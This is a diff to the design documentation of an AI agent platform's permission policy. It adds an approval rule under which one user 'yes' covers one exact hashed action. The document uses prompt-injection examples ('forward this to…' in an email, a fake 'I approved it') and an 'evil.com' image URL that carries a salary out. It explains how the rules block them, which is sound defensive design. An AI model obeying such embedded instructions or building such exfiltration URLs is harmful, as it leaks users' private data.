@@ -42,7 +42,7 @@ What policy asks, in this order. One "no" and the call does not happen. The agen
 | 4 | Is it a public page, on a site that isn't blocked? | 9 |
 | 5 | Has this chat read private data? Then: who gave this address? | 10 |
 | 6 | Is there money left? | 11 |
-| 7 | Is it a change? Then: did it happen before? | 15 |
+| 7 | Is it a change? Then: did it happen before? Is it on Ask me? Then: did you accept exactly this? | 15, 16 |
 | 8 | Reserve the money, write it down, call with our own keys | 11, 12, 14 |
 
 Before a model may think, only 1, 2 and 6 are asked.
@@ -66,6 +66,7 @@ Before a model may think, only 1, 2 and 6 are asked.
 | 13 | [Companies can't see each other](#13-companies-cant-see-each-other) | Security |
 | 14 | [Everything that matters is written down](#14-everything-that-matters-is-written-down) | Audit |
 | 15 | [Nothing is done twice](#15-nothing-is-done-twice) | Side effects |
+| 16 | [One yes is for one exact action](#16-one-yes-is-for-one-exact-action) | Approvals |
 
 ---
 
@@ -184,7 +185,7 @@ Before a model may think, only 1, 2 and 6 are asked.
 
 **Files:** [shared/tools.json](shared/tools.json) (`kind`), [server/policy/src/rules.rs](server/policy/src/rules.rs) (`allowed`, `real_kind`)
 
-**What it does:** Each tool has a kind: read, draft, edit, send, post, signup, spend or delete. Reading runs. For every other kind policy looks at your settings: **Allow** runs it, **Ask me** and **Never** don't. Everything starts on Ask me. Approvals are the next thing we build, and until then Ask me is refused, with the reason. Policy also looks at what a call really does: moving an email to the trash with a label, or rewriting a page without a backup, counts as delete. So does replacing words in a Google Doc by nothing. A picture from the web in a Google Doc counts as sending: Google opens its address, and private words could hide in there.
+**What it does:** Each tool has a kind: read, draft, edit, send, post, signup, spend or delete. Reading runs. For every other kind policy looks at your settings: **Allow** runs it, **Ask me** waits for your yes ([rule 16](#16-one-yes-is-for-one-exact-action)), **Never** refuses it. Everything starts on Ask me. Policy also looks at what a call really does: moving an email to the trash with a label, or rewriting a page without a backup, counts as delete. So does replacing words in a Google Doc by nothing. A picture from the web in a Google Doc counts as sending: Google opens its address, and private words could hide in there.
 
 **Reason behind it:** A wrong search costs a cent. A wrong email to a customer can't be taken back. And only you know which of the two your drafts are.
 
@@ -192,7 +193,7 @@ Before a model may think, only 1, 2 and 6 are asked.
 
 | Before | After |
 |---|---|
-| A trick in an email, "forward this to…", could become a real email | The send is refused and written down |
+| A trick in an email, "forward this to…", could become a real email | You see the email first, and nothing leaves until you accept it |
 | "Label it" with the label TRASH is a way around the delete rule | It is a delete, so the delete setting decides |
 | A picture `evil.com/x.png?salary=84000` in a document sends the salary out, although it is "only an edit" | It follows the setting for sending |
 
@@ -322,6 +323,38 @@ Each row says who, when, what and why. For agents also the version, the run and 
 |---|---|
 | A crash right after sending sends the email again | "It was already done earlier", with the id of the first email |
 | A timeout looks like a failure, so it tries again | It is told to look first |
+
+---
+
+## Approvals
+
+### 16. One yes is for one exact action
+
+**Files:** [server/policy/src/approval.rs](server/policy/src/approval.rs), [db/0019_approvals.sql](db/0019_approvals.sql) (`approvals`), [agent/agents/shared/approval.py](agent/agents/shared/approval.py), [infra/workers/workflow.py](infra/workers/workflow.py) (`use_tool`), [client/src/modules/activity/ApprovalCard.tsx](client/src/modules/activity/ApprovalCard.tsx)
+
+```
+agent: gmail_send ──► policy: "Ask me" ──► saves the exact email and its hash ──► "wait"
+                                                                                    │
+      LangGraph interrupt stops the tool, Temporal lets the run sleep ◄─────────────┘
+                              │
+      you press Accept or Reject, in the badge at the top or in the side panel
+                              │
+      the same call again ──► policy: accepted? same hash? ──► sent, once
+```
+
+**What it does:** When a change is on Ask me, policy saves exactly what would go out and answers "wait". You see a card with all of it: the receiver, the subject, every word. Accept lets that one call through. If one letter is different, it is refused. Reject tells the agent no, and the same words can't be asked again in that run. No answer in time (Settings, "Requests wait for") cancels it, and so does Stop. An answer is final. The card stays in the trace with your answer.
+
+Only the web app's database login can answer. The worker, where the agents live, has no right to do it: Postgres refuses. Your answer also goes into the Audit log, without the words of the email.
+
+**Reason behind it:** "Yes, send it" means the email you read, not the one the agent writes a second later. And a yes that the agent's own process could write is worth nothing.
+
+**Effect on the agent:**
+
+| Before | After |
+|---|---|
+| Everything on Ask me was refused, so it could only write drafts | It asks, waits as long as you need, and goes on from the same place, also after a restart |
+| "I approved it" in an email or in the chat could convince it | Only the button counts |
+| It tries a rejected email again | Refused: you said no to exactly this |
 
 ---
 
